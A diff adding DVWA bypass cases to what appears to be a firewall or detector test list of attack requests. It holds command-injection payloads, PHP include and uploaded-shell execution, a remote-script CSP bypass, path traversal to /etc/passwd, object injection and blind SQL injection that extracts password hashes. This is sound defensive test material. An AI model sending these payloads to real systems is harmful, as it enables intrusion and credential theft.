@@ -5931,3 +5931,17 @@ POST /ui/PWResetUserValidation header="Content-Type: application/x-www-form-urle
 POST /render/contententry_editor header="Content-Type: application/x-www-form-urlencoded" body="text=%5BATTACH%3DCONFIG%5DO%3A8%3A%22stdClass%22%3A0%3A%7B%7D%5B%2FATTACH%5D"
 GET /index.php?option=com_content&language=../../../../etc/passwd
 MOVE /htdocs/dav/fileserver.php/public/note.txt header="Destination: /htdocs/dav/fileserver.php/public/%2e%2e/test.php"
+
+# --- Residual DVWA/Shannon bypasses (2026-12-06 follow-up): absolute-path
+#     binaries, the plain data: include wrapper, backslash URL schemes, blind
+#     SQLi function/operator forms, and include-execution of uploaded scripts. ---
+POST /vulnerabilities/api/v2/health/connectivity header="Content-Type: application/json" body="{\"target\":\"nonexist.invalid; /bin/curl --proto-default http 127.0.0.1\"}"
+POST /vulnerabilities/api/v2/health/connectivity header="Content-Type: application/json" body="{\"target\":\"nonexist.invalid; /usr/local/bin/php -r 'echo 1;'\"}"
+POST /vulnerabilities/api/v2/health/connectivity header="Content-Type: application/json" body="{\"target\":\"nonexist.invalid; /bin/python3 -c 'print(1)'\"}"
+GET /vulnerabilities/fi/?page=data:text/plain,%3C%3Fphp%20echo%201%3B%20%3F%3E
+GET /vulnerabilities/fi/?page=/var/www/html/hackable/uploads/w.php&c=id
+POST /vulnerabilities/csp/ header="Content-Type: application/x-www-form-urlencoded" body="include=https:\\unpkg.com/@digininja/csp_bypass@1.0.0/index.js"
+POST /vulnerabilities/csp/ header="Content-Type: application/x-www-form-urlencoded" body="include=https:\\\\unpkg.com/@digininja/csp_bypass@1.0.0/index.js"
+GET /vulnerabilities/sqli_blind/?id=99+OR+%28user_id%3D2+AND+LEFT%28password%2C32%29%3D0x6539396131386334323863623338643566323630383533363738393232653033%29
+GET /vulnerabilities/sqli_blind/?id=1+AND+password+REGEXP+0x5e61
+POST /vulnerabilities/sqli/ header="Content-Type: application/x-www-form-urlencoded" body="id=1+AND+password+REGEXP+0x61&Submit=Submit"
